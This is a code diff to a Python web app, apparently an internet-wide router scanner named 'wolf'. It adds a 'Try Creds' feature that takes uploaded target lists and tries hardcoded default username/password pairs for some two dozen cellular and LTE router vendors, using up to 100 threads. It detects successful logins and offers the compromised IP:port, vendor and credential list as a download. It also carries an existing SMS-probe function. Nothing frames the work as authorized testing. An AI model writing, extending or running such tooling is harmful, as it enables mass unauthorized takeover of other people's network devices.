@@ -431,7 +431,10 @@ tr:hover td{background:rgba(0,255,157,.03)}
 <div class="grid-3">
 <div><label>Timeout (sec):</label><input type="number" id="wolfTimeout" value="4" min="1" max="30" required></div>
 <div><label>Threads:</label><input type="number" id="wolfThreads" value="40" min="1" max="100" required></div>
-<div style="display:flex;align-items:flex-end;padding-bottom:16px;"><label style="margin:0;display:flex;align-items:center;gap:8px;cursor:pointer;"><input type="checkbox" id="wolfProbe" style="width:auto;margin:0;"><span>SMS Probe</span></label></div>
+<div style="display:flex;flex-direction:column;align-items:flex-start;padding-bottom:8px;">
+<label style="margin:0 0 6px 0;display:flex;align-items:center;gap:6px;cursor:pointer;"><input type="checkbox" id="wolfProbe" style="width:auto;margin:0;"><span>SMS Probe</span></label>
+<label style="margin:0;display:flex;align-items:center;gap:6px;cursor:pointer;"><input type="checkbox" id="wolfCreds" style="width:auto;margin:0;"><span>Try Creds</span></label>
+</div>
 </div>
 <div style="display:flex;gap:10px">
 <button type="submit" id="wolfScanBtn" class="btn btn-blue" style="flex:1">🚀 Start Scan</button>
@@ -444,15 +447,17 @@ tr:hover td{background:rgba(0,255,157,.03)}
 <p id="wolfScanProgress" style="font-size:13px;color:#9ca3af;margin:8px 0"></p>
 <div style="display:flex;gap:8px;flex-wrap:wrap;margin-bottom:15px">
 <span class="badge badge-success" id="wolfFoundBadge">🐺 Found: 0</span>
+<span class="badge" style="background:rgba(34,211,238,.15);color:#22d3ee;border:1px solid rgba(34,211,238,.3)" id="wolfCredsBadge">🔑 Creds: 0</span>
 <span class="badge" style="background:rgba(255,255,255,.1);color:#9ca3af" id="wolfDoneBadge">✅ Done: 0</span>
 </div>
 <div id="wolfVendorSection" style="display:none;margin-bottom:15px">
 <h3 style="color:#9ca3af;font-size:14px;margin-bottom:8px;">📥 تحميل حسب النوع</h3>
 <a id="wolfDownloadAllLink" class="download-link" href="#" style="margin:4px;background:rgba(16,185,129,.2);border-color:#10b981">📥 All (TXT)</a>
+<a id="wolfDownloadCredsLink" class="download-link" href="#" style="margin:4px;background:rgba(34,211,238,.2);border-color:#22d3ee;display:none">🔑 Creds (TXT)</a>
 <div id="wolfVendorList" style="display:flex;flex-wrap:wrap;gap:8px;margin-top:10px"></div>
 </div>
 <div class="table-container"><table id="wolfScanTable">
-<thead><tr><th>#</th><th>Target</th><th>Vendor</th><th>Score</th><th>Probe</th><th>Title</th></tr></thead>
+<thead><tr><th>#</th><th>Target</th><th>Vendor</th><th>Score</th><th>Probe</th><th>Creds</th><th>Title</th></tr></thead>
 <tbody></tbody></table></div>
 </div>
 </div>
@@ -1089,6 +1094,7 @@ try{
     fd.append('timeout', document.getElementById('wolfTimeout').value);
     fd.append('threads', document.getElementById('wolfThreads').value);
     if(document.getElementById('wolfProbe').checked) fd.append('probe', 'true');
+    if(document.getElementById('wolfCreds').checked) fd.append('try_creds', 'true');
     try{
       var r = await fetch('/start-wolf-scan', {method:'POST', body:fd});
       var d = await r.json();
@@ -1135,12 +1141,28 @@ try{
       }
       document.getElementById('wolfScanProgress').textContent = d.done + '/' + d.total + ' (' + pct + '%) - ' + d.status + etaTxt;
       document.getElementById('wolfFoundBadge').textContent = '🐺 Found: ' + (d.found_count || 0);
+      document.getElementById('wolfCredsBadge').textContent = '🔑 Creds: ' + (d.creds_count || 0);
+      var credsDl = document.getElementById('wolfDownloadCredsLink');
+      if(credsDl){
+        if((d.creds_count || 0) > 0){
+          credsDl.style.display = 'inline-block';
+          credsDl.href = '/download-wolf-creds/' + current;
+        } else {
+          credsDl.style.display = 'none';
+        }
+      }
       document.getElementById('wolfDoneBadge').textContent = '✅ Done: ' + d.done;
       var html = '';
       (d.results || []).slice().reverse().forEach(function(x, i){
         var probeB = (x.probe && x.probe !== 'none') ? '<span class="badge badge-success">📱 '+esc(x.probe)+'</span>' : '<span class="badge badge-normal">-</span>';
+        var credsB = '<span class="badge badge-normal">-</span>';
+        if(x.creds && x.creds.success){
+          credsB = '<span class="badge badge-success">🔑 '+esc(x.creds.success)+'</span>';
+        } else if(x.creds && x.creds.note){
+          credsB = '<span class="badge badge-normal" title="'+esc(x.creds.note)+'">-</span>';
+        }
         var sc = x.score >= 150 ? '#2ecc71' : x.score >= 100 ? '#f39c12' : '#3498db';
-        html += '<tr><td>'+(i+1)+'</td><td dir="ltr">'+esc(x.ip)+':'+x.port+'</td><td dir="ltr">'+esc(x.vendor||'-')+'</td><td dir="ltr" style="color:'+sc+';font-weight:bold">'+x.score+'</td><td>'+probeB+'</td><td dir="ltr" style="font-size:11px">'+esc((x.title||'-').substring(0,40))+'</td></tr>';
+        html += '<tr><td>'+(i+1)+'</td><td dir="ltr">'+esc(x.ip)+':'+x.port+'</td><td dir="ltr">'+esc(x.vendor||'-')+'</td><td dir="ltr" style="color:'+sc+';font-weight:bold">'+x.score+'</td><td>'+probeB+'</td><td>'+credsB+'</td><td dir="ltr" style="font-size:11px">'+esc((x.title||'-').substring(0,40))+'</td></tr>';
       });
       document.querySelector('#wolfScanTable tbody').innerHTML = html;
       stopBtn.style.display = (d.status === 'running') ? 'block' : 'none';
@@ -2285,7 +2307,99 @@ def _wolf_probe_sms(item, timeout=4):
             except Exception: pass
     return ",".join(probes) if probes else "none"
 
-def _wolf_scan_sync(jid, targets, timeout, threads, do_probe):
+# ===== WOLF CREDENTIALS TESTER =====
+WOLF_CRED_DB = {
+    "milesight": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","password"),("admin","admin"),("admin","milesight")]},
+    "draytek": {"method":"form","path":"/cgi-bin/login","uf":"username","pf":"password","creds":[("admin","admin"),("admin","")]},
+    "tplink_lte": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin")]},
+    "tenda_4g": {"method":"form","path":"/login/Auth","uf":"username","pf":"password","creds":[("admin","admin")]},
+    "sierra": {"method":"form","path":"/login","uf":"username","pf":"password","creds":[("user","12345"),("admin","admin"),("sconsole","12345")]},
+    "peplink": {"method":"form","path":"/cgi-bin/MANGA/login.cgi","uf":"username","pf":"password","creds":[("admin","admin")]},
+    "robustel": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin"),("admin","robustel")]},
+    "zte_cpe": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin"),("admin","")]},
+    "glinet": {"method":"form","path":"/cgi-bin/luci","uf":"luci_username","pf":"luci_password","creds":[("root",""),("admin","goodlife")]},
+    "inhand": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("adm","123456"),("admin","admin")]},
+    "fourfaith": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin"),("admin","")]},
+    "pusr": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin"),("admin","")]},
+    "multitech": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin"),("admin","")]},
+    "zyxel_lte": {"method":"form","path":"/login","uf":"username","pf":"password","creds":[("admin","1234"),("admin","admin")]},
+    "cudy": {"method":"form","path":"/cgi-bin/luci","uf":"luci_username","pf":"luci_password","creds":[("admin","admin")]},
+    "old_gprs_oem": {"method":"form","path":"/","uf":"username","pf":"password","creds":[("admin","admin"),("admin","")]},
+    "netgear_lte": {"method":"basic_auth","creds":[("admin","password"),("admin","admin")]},
+    "advantech": {"method":"basic_auth","creds":[("root","root"),("admin","admin")]},
+    "asus_4g": {"method":"basic_auth","creds":[("admin","admin")]},
+    "moxa": {"method":"skip","creds":[("admin","moxa")],"note":"needs MD5 nonce"},
+    "huawei_cpe": {"method":"skip","creds":[("admin","admin")],"note":"needs SHA256+token"},
+    "qtech": {"method":"skip","creds":[("admin","admin")],"note":"needs CSRF"},
+    "digi": {"method":"skip","creds":[("admin","admin")],"note":"needs special"},
+}
+
+def _wolf_detect_login_success(resp, session):
+    low = (resp.text or "").lower()
+    if 'type="password"' in low or "type='password'" in low: return False
+    if 'name="password"' in low or "name='password'" in low: return False
+    if 'name="passwd"' in low or 'name="pass"' in low: return False
+    try:
+        for c in session.cookies:
+            cn = c.name.lower()
+            if cn in ("session","sessionid","session_id","sid","auth","token","auth_token","login_token"):
+                return True
+    except Exception: pass
+    for mk in ('href="logout"', "href='/logout'", 'href="/logout"', "sign out", "log out", ">logout<"):
+        if mk in low: return True
+    ct = (resp.headers.get("Content-Type","") or "").lower()
+    if "json" in ct:
+        try:
+            j = resp.json()
+            if isinstance(j, dict):
+                if j.get("success") is True or j.get("status") == "ok" or j.get("result") == "success" or j.get("code") == 0:
+                    return True
+                if j.get("success") is False or j.get("status") == "fail":
+                    return False
+        except Exception: pass
+    url = (resp.url or "").lower()
+    if "/login" not in url and resp.status_code == 200 and len(resp.text or "") > 100:
+        return True
+    return False
+
+def _wolf_try_creds(item, timeout=4):
+    vid = item.get("vendor_id", "")
+    cfg = WOLF_CRED_DB.get(vid)
+    if not cfg: return {"tried": 0, "success": None, "note": "no creds in DB"}
+    if cfg.get("method") == "skip":
+        return {"tried": 0, "success": None, "note": cfg.get("note", "skipped")}
+    creds = cfg.get("creds", [])
+    if not creds: return {"tried": 0, "success": None, "note": "no creds"}
+    ip, port = item["ip"], item["port"]
+    proto = (item.get("url","http://") or "http://").split("://")[0] or "http"
+    base = f"{proto}://{ip}:{port}"
+    method = cfg.get("method", "form")
+    tried = 0
+    if method == "basic_auth":
+        for user, pwd in creds:
+            tried += 1
+            try:
+                sess = _wolf_make_session()
+                r = sess.get(base + "/", auth=(user, pwd), timeout=timeout, allow_redirects=True)
+                if r.status_code == 200 and 'type="password"' not in (r.text or "").lower():
+                    return {"tried": tried, "success": f"{user}/{pwd}", "note": "basic_auth"}
+            except Exception: continue
+        return {"tried": tried, "success": None, "note": "basic_auth failed"}
+    path = cfg.get("path", "/"); uf = cfg.get("uf","username"); pf = cfg.get("pf","password")
+    for user, pwd in creds:
+        tried += 1
+        try:
+            sess = _wolf_make_session()
+            sess.get(base + path, timeout=timeout, allow_redirects=True)
+            r = sess.post(base + path, data={uf: user, pf: pwd},
+                         timeout=timeout, allow_redirects=True, verify=False)
+            if _wolf_detect_login_success(r, sess):
+                return {"tried": tried, "success": f"{user}/{pwd}", "note": "form"}
+        except Exception: continue
+    return {"tried": tried, "success": None, "note": "form failed"}
+
+
+def _wolf_scan_sync(jid, targets, timeout, threads, do_probe, do_creds=False):
     job = WOLF_SCAN_JOBS[jid]
     CHUNK_SIZE = 200
     from concurrent.futures import ThreadPoolExecutor, as_completed
@@ -2308,6 +2422,10 @@ def _wolf_scan_sync(jid, targets, timeout, threads, do_probe):
                         for item in results:
                             if do_probe:
                                 item["probe"] = _wolf_probe_sms(item, timeout)
+                            if do_creds:
+                                item["creds"] = _wolf_try_creds(item, timeout)
+                                if item["creds"].get("success"):
+                                    job["creds_count"] = job.get("creds_count", 0) + 1
                             job["results"].append(item)
                             if item.get("probe") and item["probe"] != "none":
                                 job["probe_count"] = job.get("probe_count", 0) + 1
@@ -2316,9 +2434,9 @@ def _wolf_scan_sync(jid, targets, timeout, threads, do_probe):
             idx = end_idx
             _save_wolf_scan()
 
-async def _run_wolf_scan(jid, targets, timeout, threads, do_probe):
+async def _run_wolf_scan(jid, targets, timeout, threads, do_probe, do_creds=False):
     try:
-        await asyncio.to_thread(_wolf_scan_sync, jid, targets, timeout, threads, do_probe)
+        await asyncio.to_thread(_wolf_scan_sync, jid, targets, timeout, threads, do_probe, do_creds)
     except Exception as e:
         WOLF_SCAN_JOBS[jid]["error"] = str(e)[:200]
         WOLF_SCAN_JOBS[jid]["status"] = "error"; _save_wolf_scan(); return
@@ -2327,7 +2445,7 @@ async def _run_wolf_scan(jid, targets, timeout, threads, do_probe):
     _save_wolf_scan()
 
 @app.post("/start-wolf-scan")
-async def start_wolf_scan(file: UploadFile = File(...), ports_file: UploadFile = File(None), timeout: int = Form(4), threads: int = Form(40), probe: str = Form("false")):
+async def start_wolf_scan(file: UploadFile = File(...), ports_file: UploadFile = File(None), timeout: int = Form(4), threads: int = Form(40), probe: str = Form("false"), try_creds: str = Form("false")):
     if not _WOLF_FP_AVAILABLE:
         raise HTTPException(400, "fingerprints.py not found on server")
     raw = await file.read()
@@ -2369,12 +2487,13 @@ async def start_wolf_scan(file: UploadFile = File(...), ports_file: UploadFile =
     if not targets: raise HTTPException(400, "No valid targets")
     timeout = max(1, min(timeout, 30)); threads = max(1, min(threads, 100))
     do_probe = str(probe).lower() in ("true","1","yes","on")
+    do_creds = str(try_creds).lower() in ("true","1","yes","on")
     jid = str(uuid.uuid4())[:8]
     WOLF_SCAN_JOBS[jid] = {"status":"running","total":len(targets),"done":0,
-        "results":[],"probe_count":0,"timeout":timeout,"threads":threads,"probe":do_probe,
+        "results":[],"probe_count":0,"creds_count":0,"timeout":timeout,"threads":threads,"probe":do_probe,"try_creds":do_creds,
         "created_at":datetime.utcnow().isoformat(),"started_at":datetime.utcnow().isoformat()}
     _save_wolf_scan()
-    asyncio.create_task(_run_wolf_scan(jid, targets, timeout, threads, do_probe))
+    asyncio.create_task(_run_wolf_scan(jid, targets, timeout, threads, do_probe, do_creds))
     return {"job_id": jid, "total": len(targets)}
 
 @app.get("/status-wolf-scan/{jid}")
@@ -2392,6 +2511,7 @@ async def status_wolf_scan(jid: str):
         except Exception: pass
     return {"status":j.get("status",""),"total":j.get("total",0),"done":j.get("done",0),
             "found_count":len(j.get("results",[])),"probe_count":j.get("probe_count",0),
+            "creds_count":j.get("creds_count",0),
             "eta_seconds":eta,"rate_per_sec":round(rate,2) if rate else None,
             "results":j.get("results",[])[-50:]}
 
@@ -2538,6 +2658,21 @@ async def as3ad_auth_middleware(request, call_next):
             return JSONResponse({"detail": "Unauthorized"}, status_code=401)
         return RedirectResponse("/login", status_code=303)
     return await call_next(request)
+
+
+@app.get("/download-wolf-creds/{jid}")
+async def download_wolf_creds(jid: str):
+    if jid not in WOLF_SCAN_JOBS: raise HTTPException(404)
+    job = WOLF_SCAN_JOBS[jid]
+    lines = []
+    for r in job.get("results", []):
+        creds = r.get("creds") or {}
+        if creds.get("success"):
+            lines.append("%s:%s | %s | %s" % (r.get("ip",""), r.get("port",""), r.get("vendor",""), creds["success"]))
+    if not lines: raise HTTPException(400, "No creds found")
+    content = "\n".join(lines) + "\n"
+    return StreamingResponse(iter([content]), media_type="text/plain; charset=utf-8",
+        headers={"Content-Disposition": f'attachment; filename="wolf_creds_{jid}.txt"'})
 
 if __name__ == "__main__":
     import uvicorn
